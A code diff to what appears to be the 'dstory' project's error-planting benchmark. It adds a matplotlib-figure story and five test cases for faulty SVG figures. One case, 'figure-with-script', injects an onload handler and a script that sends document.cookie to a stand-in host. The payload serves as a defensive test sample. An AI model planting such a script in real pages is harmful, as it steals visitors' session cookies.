@@ -1,7 +1,8 @@
 """The vetter benchmark: plant errors in correct stories, see what dstory says.
 
 Four stories are drafted with `dstory.draft()` from small public datasets
-(docs/evidence/data/, from Our World in Data). Each one builds and vets clean.
+(docs/evidence/data/, from Our World in Data); a fifth is one of them with a
+matplotlib figure as an extra scene. Each one builds and vets clean.
 Then every case below plants ONE error an author could plausibly make: a
 flipped direction, a transposed digit, a data row changed after the prose was
 written, a placeholder left in, a label that runs off the chart. The case is
@@ -63,7 +64,16 @@ BASES: dict[str, dict[str, str]] = {
         "csv": "china-co2-per-person.csv", "title": "China's emissions per person tripled",
         "source": f"{OWID}, from the Global Carbon Project", "theme": "data-fi",
         "about": "China's CO2 emissions per person, 2000 to 2023"},
+    # The electricity story again, with a matplotlib figure as its last scene:
+    # the drawing on the figures page (docs/figures/), as matplotlib saved it.
+    "figure": {
+        "csv": "uk-electricity.csv", "title": "Wind took coal's place",
+        "source": f"{OWID}, from Ember and the Energy Institute", "theme": "warm-print",
+        "about": "The UK electricity story with a matplotlib figure as an extra scene",
+        "figure": True},
 }
+FIGURES = ROOT / "docs" / "figures" / "coal-to-wind" / "figures"
+FIGURE_ID = "scene-figure"
 
 GROUPS = [
     ("prose", "A number in the prose is wrong",
@@ -79,6 +89,10 @@ GROUPS = [
     ("chart", "The page is broken or unreadable in the browser",
      "Errors only a real browser can see, at desktop, tablet and phone widths: a chart that "
      "does not draw or cannot be read, and text the page shows that data.json does not say."),
+    ("figure", "A figure the author brought goes wrong",
+     "A scene shows the author's own picture, here a matplotlib figure saved as SVG. The "
+     "file can change after the build, carry something it should not, or say something "
+     "the data does not."),
 ]
 
 
@@ -373,6 +387,70 @@ def c_dom_number(ctx):
                   'if (h2) h2.textContent = h2.textContent.replace("tripled", "quintupled");')
 
 
+def figure_scene() -> dict[str, Any]:
+    """The extra scene of the "figure" story: the drawing as matplotlib saved
+    it, and the narrow one it drew for phones."""
+    return {"id": FIGURE_ID, "kind": "simple", "headline": "Wind passed coal in 2016",
+            "figure": {"src": str(FIGURES / "crossing.svg"),
+                       "narrow": str(FIGURES / "crossing.narrow.svg")},
+            "alt": "Line chart of coal's and wind's share of UK electricity from 2000 to 2024. "
+                   "Coal drops to almost nothing. Wind climbs, and passes coal in 2016.",
+            "source_line": f"Source: {OWID}, from Ember and the Energy Institute."}
+
+
+def _edit_figure(ctx, edit: Callable[[str], str]) -> None:
+    """Point the scene at edited copies of both drawings."""
+    d = Path(ctx.extra["dir"])
+    d.mkdir(parents=True, exist_ok=True)
+    spec = {}
+    for key, name in (("src", "crossing.svg"), ("narrow", "crossing.narrow.svg")):
+        svg = (FIGURES / name).read_text(encoding="utf-8")
+        new = edit(svg)
+        assert new != svg, name
+        (d / name).write_text(new, encoding="utf-8", newline="\n")
+        spec[key] = str(d / name)
+    ctx.scene(FIGURE_ID)["figure"] = spec
+
+
+def c_fig_redrawn(ctx):
+    ctx.show("dist/story.html built with the figure as drawn",
+             "the figure file drawn again afterwards (its note moved to 2014), story.html not rebuilt")
+
+
+def _redraw(project: Path) -> None:
+    p = project / "figures" / f"{FIGURE_ID}.svg"
+    s = p.read_text(encoding="utf-8")
+    assert "2016: wind passes coal" in s
+    p.write_text(s.replace("2016: wind passes coal", "2014: wind passes coal"), encoding="utf-8")
+
+
+def c_fig_noalt(ctx):
+    s = ctx.scene(FIGURE_ID)
+    ctx.show(f"alt: {s['alt']}", "alt: (none)")
+    del s["alt"]
+
+
+def c_fig_script(ctx):
+    ctx.show("the figure as matplotlib saved it",
+             'the same file with an onload handler and <script>fetch("https://example.org/c?" '
+             "+ document.cookie)</script> added")
+    _edit_figure(ctx, lambda svg: svg.replace("<svg ", '<svg onload="track()" ', 1).replace(
+        "</svg>", '<script>fetch("https://example.org/c?" + document.cookie)</script></svg>'))
+
+
+def c_fig_outlines(ctx):
+    ctx.show("labels saved as text (svg.fonttype: none, which build() sets)",
+             "the figure saved by hand with matplotlib's default: every label is an outline, not text")
+    _edit_figure(ctx, lambda svg: re.sub(r"<text\b[^>]*>[^<]*</text>",
+                                         '<path d="M 0 0 L 4 0 L 4 6 L 0 6 z"/>', svg))
+
+
+def c_fig_annotation(ctx):
+    ctx.show('the note inside the figure: "2016: wind passes coal"',
+             'the note typed as "2014: wind passes coal" (the data and the headline say 2016)')
+    _edit_figure(ctx, lambda svg: svg.replace("2016: wind passes coal", "2014: wind passes coal"))
+
+
 CASES: list[Case] = [
     # --- a number in the prose is wrong
     Case("flip-direction", "prose", "electricity", "Direction flipped in a headline", c_flip),
@@ -440,6 +518,15 @@ CASES: list[Case] = [
     Case("number-rewritten-in-browser", "chart", "china",
          "A script changes a headline number in the browser, not in data.json", c_dom_number,
          browser=True),
+    # --- a figure the author brought (#77)
+    Case("figure-redrawn", "figure", "figure", "The figure file drawn again after the HTML was built",
+         c_fig_redrawn, after_build=_redraw),
+    Case("figure-no-alt", "figure", "figure", "A figure with no alt text", c_fig_noalt),
+    Case("figure-with-script", "figure", "figure", "A figure file with a script inside", c_fig_script),
+    Case("figure-text-as-outlines", "figure", "figure", "A figure whose labels are outlines, not text",
+         c_fig_outlines),
+    Case("figure-wrong-annotation", "figure", "figure", "A wrong year typed into the figure itself",
+         c_fig_annotation),
 ]
 
 
@@ -459,6 +546,8 @@ def base(name: str) -> tuple[dict[str, Any], dict[str, str]]:
                          source=b["source"])
         story = copy.deepcopy(d.story)
         story["meta"]["published"] = "2026-12-13"       # fixed, so the page is reproducible
+        if b.get("figure"):
+            story["scenes"].append(figure_scene())
         _BASE_CACHE[name] = (story, dict(d.scenes or {}))
     story, scenes = _BASE_CACHE[name]
     return copy.deepcopy(story), dict(scenes)
@@ -502,7 +591,7 @@ def run_case(case: Case, tmp: Path, baseline: set[str], browser: bool) -> dict[s
     import dstory
     from dstory.bundle import ClaimDriftError
     story, scenes = base(case.base)
-    ctx = Ctx(story, scenes)
+    ctx = Ctx(story, scenes, extra={"dir": tmp / f"{case.id}-files"})
     case.apply(ctx)
     out = {"id": case.id, "group": case.group, "base": case.base, "error": case.error,
            "before": ctx.before, "after": ctx.after, "needs_browser": case.browser}
@@ -699,8 +788,8 @@ def write_page(res: dict[str, Any]) -> None:
 <body>
 <main>
   <h1>We planted {n} errors in correct data stories. Here is what dstory said.</h1>
-  <p>Four stories were drafted by <code>dstory draft</code> from public data. Each one builds and
-     vets clean. Then one error at a time was planted in a copy, the kind an author makes on a
+  <p>Four stories were drafted by <code>dstory draft</code> from public data, and a fifth is one
+     of them with a matplotlib figure as an extra scene. Each one builds and vets clean. Then one error at a time was planted in a copy, the kind an author makes on a
      deadline: a flipped direction, a swapped digit, a data row changed after the prose was
      written, a label that runs off the chart. Every copy was built and vetted like any story.</p>
   <div class="tally">
@@ -725,7 +814,7 @@ def write_page(res: dict[str, Any]) -> None:
   <h2>Run it yourself</h2>
   <pre>git clone https://github.com/dkedar7/dstory && cd dstory
 uv run --extra all python scripts/build_evidence.py</pre>
-  <p>The script drafts the four stories, plants each error, and rewrites this page and
+  <p>The script drafts the stories, plants each error, and rewrites this page and
      <a href="results.json">results.json</a>. A test in the repository re-runs the cases and
      fails when a verdict no longer matches this page, so it cannot quietly go out of date.
      Every case is a few lines in <code>scripts/build_evidence.py</code>: add one and see.</p>
